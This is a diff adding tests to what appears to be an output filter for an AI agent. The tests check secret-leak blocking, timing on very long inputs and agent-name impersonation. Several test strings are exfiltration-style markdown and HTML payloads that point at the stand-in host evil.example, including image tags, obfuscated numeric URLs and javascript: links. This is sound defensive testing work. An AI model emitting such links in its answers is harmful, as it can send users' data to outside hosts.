@@ -234,7 +234,11 @@ test('an ordinary answer goes out, and a very long one says so', () => {
   const long = checkOut('a '.repeat(15000));
   assert.equal(long.ok, true);
   assert.equal(long.text, `${'a '.repeat(10000)}\nIt is longer. Ask for a part.`);
-  assert.equal(checkOut(`${'a '.repeat(15000)}${SECRET}`, { secrets: [SECRET] }).ok, false);
+  // A secret that is sent, or lies across the cut, holds the answer. What stays behind is never sent.
+  for (const before of [19000, 19995]) assert.equal(checkOut(`${'a'.repeat(before)} ${SECRET}`, { secrets: [SECRET] }).ok, false, String(before));
+  const behind = checkOut(`${'a '.repeat(15000)}${SECRET}`, { secrets: [SECRET] });
+  assert.equal(behind.ok, true);
+  assert.ok(!behind.text.includes(SECRET));
 });
 
 test('a hidden character in the words of a connected tool is found', () => {
@@ -353,4 +357,67 @@ test('a saved secret is seen split, in capitals or in other letters', () => {
 test('a name that starts like one of ours gets no name', () => {
   for (const name of ['R\u00e9x Agent', 'Rex Agent 1', 'Rex Desk Support', 'RexDesk App Agent', 'System check']) assert.equal(cleanName(name), '', name);
   for (const name of ['Rexford', 'My Rex', 'Ren\u00e9', 'Systematic']) assert.equal(cleanName(name), name, name);
+});
+
+const atOnce = (row, run = checkOut) => {
+  const from = performance.now();
+  run(row);
+  assert.ok(performance.now() - from < 1000, `${row.slice(0, 20)} of ${row.length}`);
+};
+
+test('a long row of number signs in a link is checked at once', () => atOnce(`[a](${'#'.repeat(50000)}!)`));
+test('a long row of line numbers in a link is checked at once', () => atOnce(`[a](x${':1'.repeat(25000)}!)`));
+test('a long row of dots after an address is checked at once', () => atOnce(`https://${'.'.repeat(50000)}x`));
+test('other long rows are checked at once', () => {
+  atOnce(`${'/'.repeat(150000)}x`);
+  atOnce('a'.repeat(3e6));
+  atOnce('['.repeat(100000), row => assert.equal(insidePattern('.', row), false));
+  atOnce('='.repeat(100000), row => checkOut('x', { secrets: [row] }));
+  atOnce('a/'.repeat(15000), row => assert.equal(insidePath('.', row), ''));
+});
+
+test('what lies far behind the limit is not read, and the answer says it is longer', () => {
+  const sent = checkOut(`${'\u2060'.repeat(120000)}${SECRET}`, { secrets: [SECRET] });
+  assert.equal(sent.ok, true);
+  assert.equal(sent.text, '\nIt is longer. Ask for a part.');
+});
+
+test('word checks read no more than can go out', () => {
+  assert.equal(folded('a'.repeat(3e6)).length, 20000);
+});
+
+const held = (code, ...answers) => { for (const answer of answers) assert.ok(codes(checkOut(answer).found).includes(code), answer); };
+
+test('a picture with an angle bracket in its title is held', () => held('embed',
+  '<input type="image" title="<" src="//evil.example/x.png?d=1">', '<a title="<" href="//evil.example">x</a>', '<a\ntitle=">"\nhref="//evil.example">',
+  '<b$ style="background:url(//evil.example)">x</b$>', '<a< title="1" href="//evil.example">'));
+test('a reference whose name holds a bracket is held', () => held('link',
+  '[x][a\\]b]\n\n[a\\]b]: https:evil.example?d=1', '[x][a\\]b]\n\n[a\\]b]: //evil.example'));
+test('a web address followed by a number is not taken for a line', () => held('link',
+  '[d](https:3221226219#data)', '[d](HTTP:3221226219)', '[d]: javascript:1', '[d](vscode:open)'));
+test('a link on the next line of a quote, or behind a low line, is held', () => {
+  held('link', '> [a]:\n> //evil.example', '> [x](\n> //evil.example)', '_https://evil.example/?d=1_');
+  held('path', 'see x//home/bob/notes');
+});
+
+test('code with angle brackets and settings is not held', () => {
+  for (const answer of ['List<String> data = new ArrayList<>();', 'const data: Map<string, number> = new Map();', 'const data = await load<Task>(id);', 'if (items[0]:\n\n  see the note: it is short', '[a](src/net.js:42-58)', '[a](docs/MAP.md#a:b)'])
+    assert.deepEqual(checkOut(answer).found, [], answer);
+});
+
+test('a name of ours written as one word gets no name', () => {
+  for (const name of ['RexDeskSupport', 'RexAgent2', 'Rex-Desk']) assert.equal(cleanName(name), '', name);
+  assert.equal(cleanName('Rexford'), 'Rexford');
+});
+
+test('a pattern with an empty set at its start is refused', () => {
+  assert.equal(insidePattern('.', '[]+-0][]+-0]/x'), false);
+});
+
+test('an answer far too long is cut before the checks and says so', () => {
+  for (const answer of ['a'.repeat(200000), 'a\u2060'.repeat(60000), '\ud83d\ude00'.repeat(60000)]) {
+    const sent = checkOut(answer);
+    assert.equal(sent.ok, true, answer.slice(0, 4));
+    assert.ok(sent.text.endsWith('It is longer. Ask for a part.'), answer.slice(0, 4));
+  }
 });
